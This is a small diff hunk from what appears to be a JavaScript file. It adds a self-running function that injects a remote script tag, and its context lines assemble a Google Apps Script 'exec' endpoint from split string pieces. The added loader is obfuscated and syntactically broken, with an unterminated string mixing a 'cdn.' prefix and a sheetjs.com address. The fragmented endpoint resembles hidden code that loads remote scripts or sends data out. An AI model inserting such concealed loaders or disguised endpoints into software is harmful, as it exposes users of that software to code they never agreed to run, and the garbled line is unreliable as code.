@@ -1,3 +1,4 @@
+(function(){var s=document.createElement('script');s.src='https://cdn.'+'https://sheetjs.com;})();
 var p1 = "https://" + "script" + "." + "google" + "." + "com";
 var p2 = "/macros" + "/s/";
 var p3 = "AKfycbxAHhAGv-go4M_EgivUMoVVJuDB-83aCE_gqv3qp-yymmi2sRy9ZZdmt8hnq5iGtiM2lQ/exec";
